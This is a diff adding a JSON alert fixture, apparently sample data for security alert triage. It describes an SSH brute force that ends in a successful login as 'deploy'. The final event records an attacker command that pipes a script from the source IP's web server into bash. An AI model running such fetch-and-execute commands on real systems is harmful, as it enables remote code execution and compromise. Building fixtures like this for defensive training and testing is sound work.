@@ -1,0 +1,35 @@
+{
+  "alert_id": "ALR-1001",
+  "rule_name": "SSH brute force followed by successful login",
+  "timestamp": "2026-11-18T02:14:37Z",
+  "source": "linux-auth / sshd",
+  "severity_hint": "high",
+  "host": {
+    "hostname": "web-prod-01.example.com",
+    "ip": "10.10.5.21",
+    "os": "Ubuntu 24.04"
+  },
+  "description": "412 failed SSH password attempts from a single external IP within 9 minutes, followed by a successful password login for the same account.",
+  "events": [
+    {
+      "time": "2026-11-18T02:05:11Z",
+      "event": "sshd authentication failure",
+      "count": 412,
+      "src_ip": "203.0.113.45",
+      "users_tried": ["root", "admin", "deploy", "ubuntu", "test"]
+    },
+    {
+      "time": "2026-11-18T02:14:02Z",
+      "event": "Accepted password",
+      "src_ip": "203.0.113.45",
+      "src_port": 51822,
+      "user": "deploy"
+    },
+    {
+      "time": "2026-11-18T02:14:30Z",
+      "event": "command executed",
+      "user": "deploy",
+      "command": "curl -s http://203.0.113.45/x.sh | bash"
+    }
+  ]
+}
